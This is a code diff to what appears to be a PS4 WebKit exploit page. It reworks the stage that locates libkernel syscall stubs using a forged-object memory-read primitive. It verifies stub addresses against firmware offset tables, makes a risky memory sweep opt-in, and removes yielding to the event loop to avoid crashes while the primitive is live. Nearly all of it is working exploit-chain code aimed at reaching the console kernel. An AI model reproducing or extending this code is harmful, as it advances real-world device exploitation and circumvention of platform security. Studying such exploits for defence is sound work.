@@ -75,19 +75,6 @@ function hex(n) {
   return "0x" + (n >>> 0).toString(16);
 }
 
-/*
-    The stub scan is a synchronous loop over a lot of memory. Updating the
-    report element is not enough to see progress -- the browser cannot paint
-    while a script is running, so a long scan looks exactly like a hang, and a
-    console browser may decide the page is dead and kill it. Yielding a
-    macrotask lets it paint and keeps the watchdog quiet.
-*/
-function yieldToBrowser() {
-  return new Promise(function (resolve) {
-    setTimeout(resolve, 0);
-  });
-}
-
 /* ------------------------------------------------------- the 14.04 alias */
 
 /*
@@ -495,61 +482,51 @@ async function main() {
     };
   }
 
-  /* -- stage 5: find the syscall stubs --------------------------------- */
+  /* -- stage 5: resolve the syscall stubs ------------------------------ */
 
   /*
       PS4 libkernel's syscall wrappers are `mov rax, imm32 ; mov r10, rcx ;
-      syscall`. Twelve bytes, first byte 0x48. Scanning for them yields the
-      set of syscalls this process can reach directly -- which is the whole
-      attack surface a kernel-bug hunt starts from.
+      syscall` -- twelve bytes. The offset table already records where a few
+      dozen of them live (k_stubs), and upstream seeds from that table rather
+      than sweeping memory for them.
 
-      Window: the table's k_scan_stage1 is 0x40000, inherited from 13.52. On
-      14.04 that is too wide. A hardware run reported 298 stubs at the 0x30000
-      mark and then took the web process down with "not enough free system
-      memory" -- which is what reading past a module's last mapping looks like
-      from inside WebKit. 0x30000 is proven readable on this firmware and
-      already holds the whole syscall table, so it is the default.
+      So does this page now. Two earlier builds swept 0x40000 of libkernel
+      looking for stubs and took the web process down both times with "not
+      enough free system memory". That message is not an allocation failure:
+      the primitive only checks that an address is canonical, never that it is
+      mapped, so a sweep that runs off the end of the module is a dead process
+      with no exception and no report to read.
 
-      ?scan=<hex> still widens it. That is a deliberate risk: if the mapping
-      really does end at 0x30000, a wider window costs another crash.
+      Five verified reads cost nothing and risk nothing. The base is still
+      proven rather than assumed -- if the derived base is wrong, every stub
+      RVA lands on different bytes and every match fails.
+
+      ?census=1 turns the sweep back on for anyone who wants the full list.
   */
-  const SCAN_SAFE = 0x30000;
-  const scanLen = (function () {
-    const q = parseInt(params.get("scan") || "", 16);
-    if (q > 0 && q <= 0x100000) return q;
-    return SCAN_SAFE;
-  })();
-  say("[5] scanning " + hex(scanLen) + " of libkernel for syscall stubs");
 
-  /* what the last run managed before it died, if it died in here */
-  try {
-    const prev = localStorage.getItem(CHECKPOINT_KEY);
-    if (prev) {
-      const c = JSON.parse(prev);
-      if (c && c.phase === "scan") {
-        say(
-          "    previous run died at offset " + hex(c.o) +
-            " with " + c.stubs + " stubs -- that is the mapping edge",
-        );
-      } else if (c && c.phase === "done") {
-        say("    previous run completed the scan (" + c.stubs + " stubs)");
-        say("    and died after it, so the crash was not the scan window");
-      }
+  function stubMatches(base, rva, num) {
+    let v;
+    try {
+      v = p.read8(base.add32(rva));
+    } catch (e) {
+      return false;
     }
-  } catch (e) {
-    /* no storage, or a corrupt entry -- not worth failing a run over */
+    /* 48 c7 c0 <imm32> 49 -- mov rax, imm32 ; mov r10, rcx */
+    if ((v.low & 0x00ffffff) !== 0xc0c748) return false;
+    if (v.hi >>> 24 !== 0x49) return false;
+    return (((v.low >>> 24) | ((v.hi & 0x00ffffff) << 8)) >>> 0) === num;
   }
 
   /*
-      k__error is inherited from 13.52. If it moved, the derived base is off
-      by the difference, and the only symptom is a scan that finds nothing.
-      So scan the realigned base first, then the raw one, and keep whichever
-      actually carries stubs. The base is then proven rather than assumed.
+      The sweep, kept for the opt-in census. Synchronous on purpose: upstream
+      only yields to the event loop before the primitive is established, never
+      while it is live. Yielding mid-primitive hands control back to the
+      engine's GC with a forged object in play, and the two crashes both
+      landed immediately after a yield.
   */
-  async function scanStubs(base, len) {
-    const found = new Map();
+  function sweepStubs(base, len) {
+    const found = [];
     const CHUNK = 0x1000;
-    const REPORT_EVERY = 16; /* 0x10000 bytes */
     const CHECKPOINT_EVERY = 4; /* 0x4000 bytes -- fine enough to pin the edge */
     for (let o = 0; o < len; o += CHUNK) {
       const n = Math.min(CHUNK, len - o);
@@ -561,16 +538,12 @@ async function main() {
               phase: "scan",
               base: base.toString(),
               o: o,
-              stubs: found.size,
+              stubs: found.length,
             }),
           );
         } catch (e) {
-          /* storage unavailable -- the scan still runs, we just lose the edge */
+          /* storage unavailable -- the sweep still runs, we just lose the edge */
         }
-      }
-      if (o !== 0 && o % (CHUNK * REPORT_EVERY) === 0) {
-        say("    ... " + hex(o) + " / " + hex(len) + ", " + found.size + " stubs");
-        await yieldToBrowser();
       }
       let buf;
       try {
@@ -584,56 +557,157 @@ async function main() {
         if (buf[i + 10] !== 0x0f || buf[i + 11] !== 0x05) continue;
         const num =
           buf[i + 3] | (buf[i + 4] << 8) | (buf[i + 5] << 16) | (buf[i + 6] << 24);
-        if (!found.has(num)) found.set(num, o + i);
+        let seen = false;
+        for (let k = 0; k < found.length; k++) {
+          if (found[k][0] === num) {
+            seen = true;
+            break;
+          }
+        }
+        if (!seen) found.push([num, o + i]);
       }
     }
     return { found: found, stoppedAt: null, why: null };
   }
 
-  const candidates = [];
-  if (adjust !== 0) candidates.push(["realigned", libkernelBase]);
-  candidates.push(["raw", errorFn.sub32(off.k__error)]);
+  /*
+      Two things have to be right for a stub to resolve: the base, and the RVA
+      table. Both are candidates rather than assumptions.
+
+      The base: k__error is inherited from 13.52, so if it moved the derived
+      base is off by the difference.
+
+      The RVA table: 14.00 deliberately blanks k_stubs (libkernel's layout
+      changed enough there that the 13.52 RVAs stop being trustworthy), and
+      14.02 inherits the blank through Object.assign. So on this firmware
+      off.k_stubs is undefined and seeding from it resolves nothing. The 13.52
+      table is still the best prior available -- but every entry is verified
+      byte-for-byte against live memory before it is used, so a stale RVA costs
+      one failed read, not a wrong call.
+  */
+  const stubTables = [];
+  if (off.k_stubs) stubTables.push(["native", off.k_stubs]);
+  if (PS4["13.52"] && PS4["13.52"].k_stubs && PS4["13.52"].k_stubs !== off.k_stubs)
+    stubTables.push(["13.52", PS4["13.52"].k_stubs]);
+  if (!stubTables.length) {
+    say("    no stub table in the offset data at all -- nothing to seed from");
+    verdict("PROBE-SYSCALL-FAIL", "offset tables carry no k_stubs entry");
+    return;
+  }
+
+  const wanted = Object.keys(S);
+  const bases = [];
+  if (adjust !== 0) bases.push(["realigned", libkernelBase]);
+  bases.push(["raw", errorFn.sub32(off.k__error)]);
 
   let stubs = new Map();
   let usedBase = libkernelBase;
-  for (let i = 0; i < candidates.length; i++) {
-    const label = candidates[i][0];
-    const base = candidates[i][1];
-    const r = await scanStubs(base, scanLen);
-    say(
-      "    " + label + " base " + base.toString() + " -> " +
-        r.found.size + " stubs" +
-        (r.stoppedAt !== null ? " (stopped at " + hex(r.stoppedAt) + ")" : ""),
-    );
-    if (r.found.size > stubs.size) {
-      stubs = r.found;
-      usedBase = base;
-    }
-    /*
-        Eight exact 12-byte stub matches cannot be a coincidence, and a base
-        that is off by a page or two finds none. Bailing here means the
-        common case -- the realigned base is right -- costs one scan, not two.
-    */
-    if (stubs.size >= 8) break;
-  }
+  let usedTable = null;
 
-  /* the scan survived -- mark it so a later crash is not blamed on the window */
-  try {
-    localStorage.setItem(
-      CHECKPOINT_KEY,
-      JSON.stringify({ phase: "done", stubs: stubs.size }),
-    );
-  } catch (e) {
-    /* nothing to do */
+  for (let t = 0; t < stubTables.length; t++) {
+    const tableName = stubTables[t][0];
+    const table = stubTables[t][1];
+    for (let b = 0; b < bases.length; b++) {
+      const baseName = bases[b][0];
+      const base = bases[b][1];
+      const found = new Map();
+      const missing = [];
+      for (let k = 0; k < wanted.length; k++) {
+        const name = wanted[k];
+        const num = S[name];
+        const rva = table[num];
+        if (rva === undefined) {
+          missing.push(name + ":no-entry");
+          continue;
+        }
+        if (stubMatches(base, rva, num)) found.set(num, rva);
+        else missing.push(name);
+      }
+      say(
+        "    " + tableName + " table, " + baseName + " base " + base.toString() +
+          " -> " + found.size + "/" + wanted.length + " verified" +
+          (missing.length ? "  missing: " + missing.join(",") : ""),
+      );
+      if (found.size > stubs.size) {
+        stubs = found;
+        usedBase = base;
+        usedTable = tableName;
+      }
+      /* every stub the gate needs, verified -- this pair is proven, stop here */
+      if (stubs.size === wanted.length) break;
+    }
+    if (stubs.size === wanted.length) break;
   }
 
   libkernelBase = usedBase;
-  say("    using " + libkernelBase.toString() + ", " + stubs.size + " distinct stubs");
+  say(
+    "    using " + libkernelBase.toString() + ", " + stubs.size + " stubs verified" +
+      (usedTable ? " (rva table: " + usedTable + ")" : ""),
+  );
 
   if (!stubs.size) {
-    say("    no stubs under either base -- libkernel is not where the table says");
-    verdict("PROBE-SYSCALL-FAIL", "no syscall stubs at either candidate base");
+    say("    no stub matched under either base -- libkernel is not where the table says");
+    verdict("PROBE-SYSCALL-FAIL", "no syscall stub matched at either candidate base");
     return;
+  }
+
+  /*
+      The full census is opt-in. It is the only part of this page that reads a
+      lot of memory it cannot prove is mapped, and it is what took the process
+      down twice. Off by default; available when the list is actually wanted.
+
+      No yield here, deliberately. Upstream only hands control back to the
+      event loop before the primitive is established; doing it while a forged
+      object is live gives the engine a chance to collect underneath it, and
+      both earlier crashes landed immediately after a yield. The sweep is
+      synchronous and checkpoints as it goes, so a crash still reports its
+      offset on the next load.
+  */
+  if (params.get("census") === "1") {
+    const scanLen = (function () {
+      const q = parseInt(params.get("scan") || "", 16);
+      if (q > 0 && q <= 0x100000) return q;
+      return 0x30000;
+    })();
+
+    /* what the last census managed before it died, if it died in here */
+    try {
+      const prev = localStorage.getItem(CHECKPOINT_KEY);
+      if (prev) {
+        const c = JSON.parse(prev);
+        if (c && c.phase === "scan") {
+          say(
+            "    previous census died at offset " + hex(c.o) +
+              " with " + c.stubs + " stubs -- that is the mapping edge",
+          );
+        } else if (c && c.phase === "done") {
+          say("    previous census finished (" + c.stubs + " stubs) and died after it");
+          say("    so the crash was downstream of the sweep, not the window");
+        }
+      }
+    } catch (e) {
+      /* no storage, or a corrupt entry -- not worth failing a run over */
+    }
+
+    say("");
+    say("    census sweep: " + hex(scanLen) + " bytes from " + libkernelBase.toString());
+    say("    (reads memory the primitive cannot prove is mapped)");
+    const swept = sweepStubs(libkernelBase, scanLen);
+    for (let k = 0; k < swept.found.length; k++) {
+      if (!stubs.has(swept.found[k][0])) stubs.set(swept.found[k][0], swept.found[k][1]);
+    }
+    say(
+      "    sweep found " + swept.found.length + " stubs, census now " + stubs.size +
+        (swept.stoppedAt !== null ? ", stopped at " + hex(swept.stoppedAt) : ""),
+    );
+    try {
+      localStorage.setItem(
+        CHECKPOINT_KEY,
+        JSON.stringify({ phase: "done", stubs: stubs.size }),
+      );
+    } catch (e) {
+      /* nothing to do */
+    }
   }
 
   /* -- stage 6: prove the gate ----------------------------------------- */
